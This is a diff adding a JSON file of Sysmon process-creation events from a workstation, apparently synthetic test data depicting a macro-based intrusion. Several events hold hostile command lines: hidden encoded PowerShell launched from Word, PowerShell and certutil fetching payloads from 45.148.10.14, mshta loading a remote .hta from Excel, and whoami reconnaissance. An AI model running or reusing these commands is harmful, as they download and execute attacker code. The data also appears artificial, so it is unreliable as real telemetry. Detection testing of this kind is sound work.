@@ -1,0 +1,972 @@
+{
+  "Events": [
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:12:03.114Z"
+          },
+          "EventRecordID": 4100,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:12:03.114"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6100-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6100"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" --profile-directory=Default"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6101-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6101"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Windows\\explorer.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "C:\\Windows\\Explorer.EXE"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:14:22.408Z"
+          },
+          "EventRecordID": 4101,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:14:22.408"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6102-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6102"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6103-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6103"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "\"WINWORD.EXE\" /n \"C:\\Users\\a.hassan\\Downloads\\Invoice_7741.docm\""
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:14:25.991Z"
+          },
+          "EventRecordID": 4102,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:14:25.991"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6104-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6104"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "powershell -nop -c \\\"IEX (New-Object Net.WebClient).DownloadString('http://45.148.10.14/stage2.ps1')\\\""
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6105-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6105"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:15:41.276Z"
+          },
+          "EventRecordID": 4103,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:15:41.276"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6106-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6106"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\certutil.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\certutil.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\certutil.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "certutil.exe -urlcache -split -f http://45.148.10.14/a.bin C:\\Users\\a.hassan\\AppData\\Local\\Temp\\a.bin"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6107-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6107"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Windows\\System32\\cmd.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "\"cmd.exe\" /c certutil -urlcache -split -f http://45.148.10.14/a.bin %TEMP%\\a.bin"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:16:02.845Z"
+          },
+          "EventRecordID": 4104,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:16:02.845"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6108-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6108"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\mshta.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\mshta.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\mshta.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "mshta.exe http://45.148.10.14/payroll.hta"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6109-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6109"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "\"EXCEL.EXE\" /n \"C:\\Users\\a.hassan\\Downloads\\Payroll_Q4.xlsm\""
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:20:11.020Z"
+          },
+          "EventRecordID": 4105,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:20:11.020"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6110-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6110"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\notepad.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\notepad.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\notepad.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "notepad.exe"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6111-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6111"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Windows\\explorer.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "C:\\Windows\\Explorer.EXE"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:21:44.663Z"
+          },
+          "EventRecordID": 4106,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:21:44.663"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6112-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6112"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "powershell.exe -NoProfile -Command Get-ChildItem C:\\Users\\a.hassan\\Documents -Filter *.xlsx"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6113-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6113"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Windows\\explorer.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "C:\\Windows\\Explorer.EXE"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "Event": {
+        "System": {
+          "Provider": {
+            "@Name": "Microsoft-Windows-Sysmon",
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          },
+          "EventID": 1,
+          "Version": 5,
+          "Level": 4,
+          "Task": 1,
+          "Opcode": 0,
+          "Keywords": "0x8000000000000000",
+          "TimeCreated": {
+            "@SystemTime": "2026-12-19T09:22:30.517Z"
+          },
+          "EventRecordID": 4107,
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Computer": "WS-FIN-07",
+          "Security": {
+            "@UserID": "S-1-5-18"
+          }
+        },
+        "EventData": {
+          "Data": [
+            {
+              "@Name": "RuleName",
+              "#text": "-"
+            },
+            {
+              "@Name": "UtcTime",
+              "#text": "2026-12-19 09:22:30.517"
+            },
+            {
+              "@Name": "ProcessGuid",
+              "#text": "{c1a9f0a0-6114-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ProcessId",
+              "#text": "6114"
+            },
+            {
+              "@Name": "Image",
+              "#text": "C:\\Windows\\System32\\cmd.exe"
+            },
+            {
+              "@Name": "FileVersion",
+              "#text": "10.0.19041.1"
+            },
+            {
+              "@Name": "Description",
+              "#text": "C:\\Windows\\System32\\cmd.exe"
+            },
+            {
+              "@Name": "Product",
+              "#text": "Microsoft Windows Operating System"
+            },
+            {
+              "@Name": "Company",
+              "#text": "Microsoft Corporation"
+            },
+            {
+              "@Name": "OriginalFileName",
+              "#text": "C:\\Windows\\System32\\cmd.exe"
+            },
+            {
+              "@Name": "CommandLine",
+              "#text": "\"cmd.exe\" /c whoami /all"
+            },
+            {
+              "@Name": "CurrentDirectory",
+              "#text": "C:\\Windows\\system32\\\\"
+            },
+            {
+              "@Name": "User",
+              "#text": "CORP\\a.hassan"
+            },
+            {
+              "@Name": "LogonGuid",
+              "#text": "{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}"
+            },
+            {
+              "@Name": "LogonId",
+              "#text": "0x3e7"
+            },
+            {
+              "@Name": "TerminalSessionId",
+              "#text": "1"
+            },
+            {
+              "@Name": "IntegrityLevel",
+              "#text": "Medium"
+            },
+            {
+              "@Name": "Hashes",
+              "#text": "SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4"
+            },
+            {
+              "@Name": "ParentProcessGuid",
+              "#text": "{c1a9f0a0-6115-6d2a-0000-0010a1b2c3d4}"
+            },
+            {
+              "@Name": "ParentProcessId",
+              "#text": "6115"
+            },
+            {
+              "@Name": "ParentImage",
+              "#text": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"
+            },
+            {
+              "@Name": "ParentCommandLine",
+              "#text": "\"chrome.exe\" --type=renderer"
+            },
+            {
+              "@Name": "ParentUser",
+              "#text": "CORP\\a.hassan"
+            }
+          ]
+        }
+      }
+    }
+  ]
+}
